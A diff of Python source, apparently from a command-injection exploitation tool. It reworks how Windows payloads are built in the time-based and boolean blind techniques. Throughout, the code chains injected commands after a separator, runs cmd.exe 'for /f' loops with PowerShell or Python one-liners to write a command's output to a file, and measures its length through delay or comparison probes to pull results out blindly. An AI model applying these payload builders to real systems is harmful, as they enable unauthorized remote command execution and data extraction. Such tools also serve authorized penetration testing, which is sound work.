@@ -77,12 +77,10 @@ def decision(separator, j, TAG, OUTPUT_TEXTFILE, timesec, http_request_method):
   if settings.TARGET_OS == settings.OS.WINDOWS:
     chain = checks.windows_separator(separator)
     if chain is not None:
-      payload = (chain +
-                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.SINGLE_WHITESPACE + "'" + TAG + "'" +
-                checks.windows_probe(checks.WINDOWS_CHAIN,
-                                     "powershell.exe -InputFormat none write-host " + checks.windows_output_bytes(windows_file_text(OUTPUT_TEXTFILE)) + ".length",
-                                     "EQU", j, timesec)
-                )
+      payload = checks.windows_write_then(chain,
+                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.SINGLE_WHITESPACE + "'" + TAG + "'",
+                checks.windows_probe_body("powershell.exe -InputFormat none write-host " + checks.windows_output_bytes(windows_file_text(OUTPUT_TEXTFILE)) + ".length",
+                                          "EQU", j, timesec))
 
   else:
     if separator in (";", "\n", "\r\n") :
@@ -136,10 +134,9 @@ def decision_alter_interpreter(separator, j, TAG, OUTPUT_TEXTFILE, timesec, http
     chain = checks.windows_separator(separator)
     if chain is not None:
       python_payload = settings.WIN_PYTHON_INTERPRETER + " -c \"with open(r'" + OUTPUT_TEXTFILE + "') as file: print(len(file.read().strip()))\""
-      payload = (chain +
-                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.SINGLE_WHITESPACE + "'" + TAG + "'" +
-                checks.windows_probe(checks.WINDOWS_CHAIN, python_payload, "EQU", j, timesec)
-                )
+      payload = checks.windows_write_then(chain,
+                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.SINGLE_WHITESPACE + "'" + TAG + "'",
+                checks.windows_probe_body(python_payload, "EQU", j, timesec))
 
   else:
     if separator in (";", "\n", "\r\n") :
@@ -184,12 +181,11 @@ def cmd_execution(separator, cmd, j, OUTPUT_TEXTFILE, timesec, http_request_meth
       # their count is the length being searched for.
       ascii_output = ("powershell.exe -InputFormat none write-host ([int[]](" +
                       checks.windows_output_bytes(windows_cmd_text(cmd)) + "))")
-      payload = (chain +
+      payload = checks.windows_write_then(chain,
                 "for /f \"tokens=* eol=\" %i in ('cmd /c \"" + ascii_output + "\"') do " +
-                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + " '%i'" +
-                checks.windows_probe(checks.WINDOWS_CHAIN,
-                                     "powershell.exe -InputFormat none write-host " + windows_file_text(OUTPUT_TEXTFILE) + ".split([char]32).length",
-                                     win_operator, j, timesec)
+                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + " '%i'",
+                checks.windows_probe_body("powershell.exe -InputFormat none write-host " + windows_file_text(OUTPUT_TEXTFILE) + ".split([char]32).length",
+                                          win_operator, j, timesec)
                 )
   else:
     settings.USER_APPLIED_CMD = cmd
@@ -276,11 +272,10 @@ def cmd_execution_alter_interpreter(separator, cmd, j, OUTPUT_TEXTFILE, timesec,
       # a '^' of the command's for its own escape and dropped it with no number of them bringing it
       # back - measured against a cmd.exe, one, two, three and four carets all arrived as none,
       # while the quoted form carries a doubled one as the character it was.
-      payload = (chain +
+      payload = checks.windows_write_then(chain,
                 "for /f \"tokens=* eol=\" %i in ('cmd /c \"" + checks.caret_escaped(cmd) + "\"') do " +
-                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + " '%i'" +
-                checks.windows_probe(checks.WINDOWS_CHAIN, python_payload, "EQU", j, timesec)
-                )
+                settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + " '%i'",
+                checks.windows_probe_body(python_payload, "EQU", j, timesec))
   else:
     settings.USER_APPLIED_CMD = cmd
     if separator in (";", "\n", "\r\n") and checks.substitution_nests():
@@ -495,11 +490,12 @@ def oracle_decision(separator, TAG, output_length, OUTPUT_TEXTFILE, holds=True):
     chain = checks.windows_separator(separator)
     if chain is None:
       return ""
-    # The write chained at the top level, the same as the delay-based 'decision()' above writes it -
-    # nested inside the probe's own quoting instead, the '&' joining it to the read would be read as
-    # literal text rather than as cmd.exe's own separator.
-    write = chain + settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.SINGLE_WHITESPACE + "'" + TAG + "'"
-    return write + bb_payloads.get_length(checks.WINDOWS_CHAIN, "type " + OUTPUT_TEXTFILE, expected, "-eq")
+    # The write run as a stage of its own before the read, the same as the delay-based 'decision()'
+    # above runs it - nested inside the probe's own quoting instead, what joins it to the read would
+    # be read as literal text rather than as cmd.exe's own operator.
+    return checks.windows_write_then(chain,
+             settings.WIN_FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.SINGLE_WHITESPACE + "'" + TAG + "'",
+             checks.windows_boolean_body(bb_payloads.windows_length("type " + OUTPUT_TEXTFILE), bb_payloads.windows_operator("-eq"), expected))
   var = settings.RANDOM_VAR_GENERATOR
   payload = (separator +
             var + "=" + settings.CMD_SUB_PREFIX + checks.print_marker(TAG) + settings.FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + separator +
